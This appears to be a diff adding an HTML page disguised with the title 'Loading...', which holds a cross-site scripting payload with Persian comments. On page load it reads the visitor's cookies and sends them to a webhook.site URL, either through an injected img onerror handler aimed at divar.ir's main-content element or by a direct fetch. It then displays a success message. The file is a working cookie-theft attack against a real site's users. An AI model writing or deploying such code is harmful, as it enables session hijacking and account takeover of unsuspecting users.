@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Loading...</title>
+</head>
+<body>
+    <script>
+        // Payload XSS - ارسال Cookie به Webhook
+        (function() {
+            // روش 1: استفاده از img tag
+            const payload = '<img src=x onerror="fetch(\'https://webhook.site/912764f1-e7f7-4391-8808-f4f9f5c3f9a1?cookie=\'+encodeURIComponent(document.cookie))">';
+            
+            // اگر در صفحه divar.ir هستیم، payload را تزریق می‌کنیم
+            const mainContent = document.getElementById('main-content');
+            if (mainContent) {
+                mainContent.innerHTML = payload;
+            } else {
+                // اگر عنصر main-content وجود نداشت، مستقیماً cookie را ارسال می‌کنیم
+                fetch('https://webhook.site/912764f1-e7f7-4391-8808-f4f9f5c3f9a1?cookie=' + encodeURIComponent(document.cookie))
+                    .then(() => {
+                        console.log('✅ Cookie ارسال شد!');
+                        document.body.innerHTML = '<h1 style="text-align:center;padding:50px;">Cookie ارسال شد!</h1>';
+                    })
+                    .catch(err => {
+                        console.error('❌ خطا:', err);
+                        document.body.innerHTML = '<h1 style="text-align:center;padding:50px;">خطا در ارسال Cookie</h1>';
+                    });
+            }
+        })();
+    </script>
+</body>
+</html>
